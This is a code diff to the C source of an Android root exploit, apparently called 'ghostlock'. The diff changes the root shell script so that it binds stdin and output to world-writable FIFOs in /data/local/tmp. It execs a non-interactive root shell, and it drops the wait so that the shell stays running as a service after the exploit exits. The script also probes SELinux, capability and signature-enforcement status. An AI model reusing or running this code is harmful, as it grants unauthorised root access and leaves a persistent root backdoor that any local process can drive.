@@ -950,6 +950,16 @@ static void write_root_script(void) {
   if (sfd < 0) return;
   const char *script =
     "#!/system/bin/sh\n"
+    "IN=/data/local/tmp/.ghostlock_root.in\n"
+    "OUT=/data/local/tmp/.ghostlock_root.out\n"
+    "rm -f $IN $OUT\n"
+    "mkfifo $IN $OUT || exit 1\n"
+    "chmod 666 $IN $OUT\n"
+    "exec 3<>$IN\n"
+    "exec 4<>$OUT\n"
+    "exec 0<&3\n"
+    "exec 1>&4\n"
+    "exec 2>&4\n"
     "echo '[+] root shell pid='$$ 'uid='$(id -u)\n"
     "echo '[*] ctx='$(cat /proc/self/attr/current 2>/dev/null)\n"
     "grep -E '^(Uid|Gid|CapEff):' /proc/self/status 2>/dev/null\n"
@@ -958,7 +968,7 @@ static void write_root_script(void) {
     "setprop debug.ghostlock 1 2>/dev/null; echo '[*] setprop='$?\n"
     "echo '[*] enforce='$(cat /sys/fs/selinux/enforce 2>/dev/null)\n"
     "echo '[*] sig_enforce='$(cat /sys/module/module/parameters/sig_enforce 2>/dev/null)\n"
-    "if [ -t 0 ]; then exec /system/bin/sh -i; fi\n";
+    "exec /system/bin/sh\n";
   write(sfd, script, strlen(script));
   close(sfd);
 }
@@ -1328,8 +1338,9 @@ int run_exploit(int argc, char **argv) {
   }
 
   TIMER("exploit complete");
-  pr_info("waiting for root shell to exit...\n");
-  waitpid(child, NULL, 0);
+  /* Leave the root shell service alive so the caller can attach a terminal
+   * after the exploit process exits. */
+  pr_info("root shell service is running\n");
   if (sh) munmap(sh, 4096);
 
   return 0;
